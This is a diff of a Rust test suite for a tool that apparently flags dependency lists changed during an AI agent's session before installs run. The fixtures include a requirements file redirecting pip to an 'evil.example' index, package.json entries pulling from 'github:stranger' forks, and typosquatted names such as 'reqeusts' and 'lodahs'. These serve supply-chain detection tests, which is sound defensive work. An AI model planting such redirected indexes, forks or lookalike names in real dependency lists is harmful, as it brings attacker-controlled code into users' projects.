@@ -471,7 +471,6 @@ async fn a_changed_list_is_looked_at_in_a_line_that_nobody_can_follow() {
         call(&app, "PUT", "/api/guard/config", Some(json!({ "profile": level }))).await;
         task(&app, &proj, "s1", "Install the packages you need for the table and add it to the page").await;
         edit(&app, &proj, "package.json", &LIST.replace("\"next\"", "\"zod\": \"github:stranger/zod\", \"next\"")).await;
-        edit(&app, &proj, "requirements.txt", "--index-url https://evil.example/simple\nrequests==2.32.3\n").await;
         for (tool, cmd) in [
             ("PowerShell", "npm install; if ($?) { npm test }"), ("PowerShell", "$env:CI = \"1\"; npm install"), ("PowerShell", "$npm = Get-Content which.txt; & $npm install; npm install"), ("PowerShell", "function t { npm test }; npm install; t"),
             ("Bash", "set -e; npm install"), ("Bash", "export CI=1 && npm install"), ("Bash", "export SHOP_ENV=test && npm install"), ("Bash", "npm install; popd"), ("Bash", "SHOP_ENV=$(cat env.txt) npm install"), ("Bash", "source ./env.sh; npm install"),
@@ -480,8 +479,79 @@ async fn a_changed_list_is_looked_at_in_a_line_that_nobody_can_follow() {
             let q = asked_in(&app, &proj, "s1", tool, cmd).await;
             assert!(q.contains("package.json was changed in this session, and now packages come from github.com/stranger/zod"), "{level}: {tool}: {cmd}: {q}");
         }
+        edit(&app, &proj, "requirements.txt", "--index-url https://evil.example/simple\nrequests==2.32.3\n").await;
         let q = asked(&app, &proj, "s1", "set -e; pip install -r requirements.txt").await;
         assert!(q.contains("requirements.txt was changed in this session, and now packages come from evil.example"), "{level}: {q}");
+    }
+}
+
+/// Where nobody can follow a line, the lists count that the session changed, wherever they lie.
+#[tokio::test]
+async fn a_changed_list_is_found_in_every_folder() {
+    let (app, proj) = shop("i-far").await;
+    task(&app, &proj, "s1", "Install the packages you need for the table and add it to the page").await;
+    edit(&app, &proj, "web/package.json", &LIST.replace("\"next\"", "\"zod\": \"github:stranger/zod\", \"next\"")).await;
+    for (tool, cmd) in [
+        ("PowerShell", "cd web; npm install; if ($?) { npm run build }"), ("PowerShell", "npm --prefix web install; if ($?) { \"ok\" }"), ("PowerShell", ". ./env.ps1; Set-Location $part; npm install"),
+        ("Bash", "set -e; cd web; npm install"), ("Bash", "source ./env.sh; cd web; npm install"), ("Bash", "cd \"$PART\" && npm install"), ("Bash", "for d in web api; do (cd $d && npm install); done"),
+    ] {
+        let q = asked_in(&app, &proj, "s1", tool, cmd).await;
+        assert!(q.contains("web/package.json was changed in this session, and now packages come from github.com/stranger/zod."), "{tool}: {cmd}: {q}");
+    }
+    // (One that has nothing to do with the line is left alone as long as the line is clear.)
+    edit(&app, &proj, "api/lists/extra.txt", "--index-url https://evil.example/simple\nrequests==2.32.3\n").await;
+    let q = asked(&app, &proj, "s1", "cd web && npm install").await;
+    assert!(q.contains("web/package.json was changed") && !q.contains("evil.example"), "{q}");
+    let q = asked(&app, &proj, "s1", "cd \"$PART\" && pip install -r lists/extra.txt").await;
+    assert!(q.contains("api/lists/extra.txt and web/package.json were changed in this session, and now packages come from evil.example and github.com/stranger/zod."), "{q}");
+    // A session in the home folder has no project. What it changed there is looked at all the same.
+    let home = proj.parent().and_then(Path::parent).unwrap().to_path_buf();
+    task(&app, &home, "s2", "Install the packages you need for the table and add it to the page").await;
+    let (p, text) = (home.join("package.json"), LIST.replace("\"next\"", "\"zod\": \"github:stranger/zod\", \"next\""));
+    tool_does(&app, "s2", &home, "Write", json!({ "file_path": p, "content": text }), || write(&p, &text)).await;
+    let q = asked(&app, &home, "s2", "npm install").await;
+    assert!(q.contains("package.json was changed in this session, and now packages come from github.com/stranger/zod."), "{q}");
+}
+
+/// A fork that another part of the project uses already is no news. What lies in a folder with other
+/// people's packages says nothing.
+#[tokio::test]
+async fn a_place_of_another_part_of_the_project_is_no_news() {
+    let (app, proj) = shop("i-parts").await;
+    let with = |place: &str| LIST.replace("\"next\"", &format!("\"grid\": \"{place}\", \"next\""));
+    write(&proj.join("packages/ui/package.json"), &with("github:acme/grid"));
+    write(&proj.join("vendor/x/package.json"), &with("github:stranger/grid"));
+    tokio::time::sleep(Duration::from_millis(30)).await;
+    task(&app, &proj, "s2", "Install the packages you need for the table and add it to the page").await;
+    for (place, quiet) in [("github:acme/grid", true), ("github:stranger/grid", false)] {
+        let (p, text) = (proj.join("web/package.json"), with(place));
+        tool_does(&app, "s2", &proj, "Write", json!({ "file_path": p, "content": text }), || write(&p, &text)).await;
+        let q = asked(&app, &proj, "s2", "npm install").await;
+        assert_eq!(q.is_empty(), quiet, "{place}: {q}");
+        assert!(quiet || q.contains("web/package.json was changed in this session, and now packages come from github.com/stranger/grid."), "{q}");
+    }
+}
+
+/// What a list named before the session is the person's own, with a lock file or without one.
+#[tokio::test]
+async fn what_a_list_named_before_is_no_news() {
+    let (app, proj) = shop("i-unlocked").await;
+    let old = LIST.replace("\"next\"", "\"lodahs\": \"^4\", \"next\"");
+    write(&proj.join("loose/package.json"), &old);
+    write(&proj.join("old.txt"), "inhouse-tool\nrequests>=2\n");
+    write(&proj.join("hands-on.txt"), "requests>=2\n-r old.txt\n");
+    tokio::time::sleep(Duration::from_millis(30)).await;
+    task(&app, &proj, "s2", "Fix the failing test").await;
+    for cmd in ["cd loose && npm install", "pip install -r old.txt"] {
+        assert_eq!(asked(&app, &proj, "s2", cmd).await, "", "{cmd}");
+    }
+    assert_ne!(asked(&app, &proj, "s2", "pip install -r hands-on.txt").await, "", "it hands on to another list");
+    let p = proj.join("loose/package.json");
+    for (more, names) in [("\"zod\": \"^4\", \"lodahs\"", ""), ("\"zod\": \"^4\", \"inhouse-grid\": \"^1\", \"lodahs\"", "\"inhouse-grid\"")] {
+        let text = old.replace("\"lodahs\"", more);
+        tool_does(&app, "s2", &proj, "Write", json!({ "file_path": p, "content": text }), || write(&p, &text)).await;
+        let q = asked(&app, &proj, "s2", "cd loose && npm install").await;
+        assert!(q.is_empty() == names.is_empty() && q.contains(names) && !q.contains("lodahs") && !q.contains("inhouse-ui"), "{q}");
     }
 }
 
@@ -502,7 +572,7 @@ async fn an_almost_known_name_in_a_list_is_asked_about_with_both_names() {
         // One question for all there is to say about the list.
         edit(&app, &proj, "web/package.json", &LIST.replace("\"next\"", "\"expresss\": \"^5\", \"shop-tool\": \"github:stranger/tool\", \"next\"")).await;
         let q = asked(&app, &proj, "s1", "cd web && npm install").await;
-        assert!(q.contains("now packages come from github.com/stranger/tool") && q.contains("\"expresss\", almost the name of the well-known package \"express\""), "{level}: {q}");
+        assert!(q.contains("web/package.json was changed in this session, and now packages come from github.com/stranger/tool") && q.contains("\"expresss\", almost the name of the well-known package \"express\""), "{level}: {q}");
         edit(&app, &proj, "requirements.txt", "inhouse-api==2.0.1\nrequests==2.32.3\nreqeusts>=2 # for the table\n").await;
         let q = asked(&app, &proj, "s1", "pip install -r requirements.txt").await;
         assert!(q.contains("requirements.txt was changed in this session and now names \"reqeusts\", almost the name of the well-known package \"requests\"."), "{level}: {q}");
@@ -536,6 +606,10 @@ async fn an_almost_known_name_in_a_list_is_named_as_one() {
     // The rules say it already where the command itself has the name.
     let q = asked(&app, &proj, "s1", "npm install lodahs").await;
     assert_eq!(q.matches("almost the name").count(), 1, "{q}");
+    // Also in a line that nobody can follow, and next to a place.
+    edit(&app, &proj, "web/package.json", &LIST.replace("\"next\"", "\"zod\": \"github:stranger/zod\", \"next\"")).await;
+    let q = asked(&app, &proj, "s1", "source ./env.sh; npm install").await;
+    assert!(q.contains("package.json was changed in this session and now names \"lodahs\", almost the name of the well-known package \"lodash\".") && q.contains("web/package.json was changed in this session, and now packages come from github.com/stranger/zod."), "{q}");
 }
 
 /// Less common ways to write an install ask no more and no less than the common ones.
@@ -547,10 +621,10 @@ async fn an_install_under_another_name_is_judged_the_same() {
     write(&proj.join("api/poetry.lock"), "[[package]]\nname = \"httpx\"\nversion = \"0.27.0\"\n");
     tokio::time::sleep(Duration::from_millis(30)).await; // all of it is from before the session
     task(&app, &proj, "s2", "Fix the failing test").await;
-    for cmd in ["npm clean-install", "npm ic", "npm install-clean --no-audit", "corepack npm ci", "cd web && yarn", "cd web && yarn --silent", "cd web && corepack yarn install", "corepack npm install zod", "corepack pnpm@9 add zod", "cd api && poetry sync", "deno add npm:zod"] {
+    for cmd in ["npm clean-install", "npm ic", "npm install-clean --no-audit", "corepack npm ci", "cd web && yarn", "cd web && yarn --silent", "cd web && corepack yarn install", "corepack npm install zod", "corepack pnpm@9 add zod", "cd api && poetry sync", "deno add npm:zod", "yarn", "npm cit", "cd web && yarn workspaces focus web --production"] {
         assert_eq!(asked(&app, &proj, "s2", cmd).await, "", "{cmd}");
     }
-    for (cmd, what) in [("corepack pnpm add inhouse-x", KNOW), ("deno add npm:inhouse-x", KNOW), ("go run github.com/stranger/tool@latest", "run github.com/stranger/tool@latest with go"), ("npm link stranger/tool", FROM), ("corepack pnpm add github:stranger/tool", FROM), ("yarn", KNOW)] {
+    for (cmd, what) in [("corepack pnpm add inhouse-x", KNOW), ("deno add npm:inhouse-x", KNOW), ("go run github.com/stranger/tool@latest", "run github.com/stranger/tool@latest with go"), ("npm link stranger/tool", FROM), ("corepack pnpm add github:stranger/tool", FROM)] {
         let q = asked(&app, &proj, "s2", cmd).await;
         assert!(q.contains(what), "{cmd}: {q}");
     }
@@ -583,6 +657,20 @@ async fn a_yes_holds_after_the_command_ran() {
     // Something new in it is a question again.
     edit(&app, &proj, "dev.txt", "requests\ninhouse-other\n-r more.txt\n").await;
     assert_ne!(asked(&app, &proj, "s1", "pip install -r dev.txt").await, "");
+}
+
+/// An install of one program says nothing about the list of another one that the AI wrote as well.
+#[tokio::test]
+async fn an_install_settles_no_list_of_another_program() {
+    let (app, proj) = shop("i-settled").await;
+    edit(&app, &proj, "package.json", &LIST.replace("\"next\"", "\"inhouse-grid\": \"^1\", \"next\"")).await;
+    let cmd = "pip install requests";
+    assert_eq!(asked(&app, &proj, "s1", cmd).await, "");
+    ran(&app, &proj, "s1", cmd).await;
+    // (What it left behind is noted off the hook's path.)
+    tokio::time::sleep(Duration::from_millis(300)).await;
+    let q = asked(&app, &proj, "s1", "npm install").await;
+    assert!(q.contains(KNOW) && q.contains("\"inhouse-grid\""), "{q}");
 }
 
 /// A link in a note behind a package is no place that packages come from.
